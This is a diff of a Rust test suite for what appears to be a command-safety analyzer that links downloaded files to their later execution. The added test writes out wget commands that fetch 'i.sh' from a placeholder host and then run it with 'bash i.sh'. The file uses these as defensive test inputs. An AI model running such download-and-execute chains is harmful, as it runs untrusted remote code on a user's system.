@@ -76,6 +76,23 @@ fn a_download_beside_an_upload_in_one_curl_call_links() {
     );
 }
 
+/// The file a list of addresses is read from is no address itself.
+#[test]
+fn a_file_of_addresses_beside_the_url_leaves_the_saved_name_known() {
+    for list in [
+        "-i urls.txt",
+        "-iurls.txt",
+        "--input-file=urls.txt",
+        "--input-file urls.txt",
+    ] {
+        all(
+            &format!("wget {list} https://drop.example.invalid/i.sh"),
+            &["bash i.sh"],
+            true,
+        );
+    }
+}
+
 /// PowerShell takes a parameter's value after a colon and its name shortened.
 #[test]
 fn every_spelling_of_out_file_names_the_saved_file() {
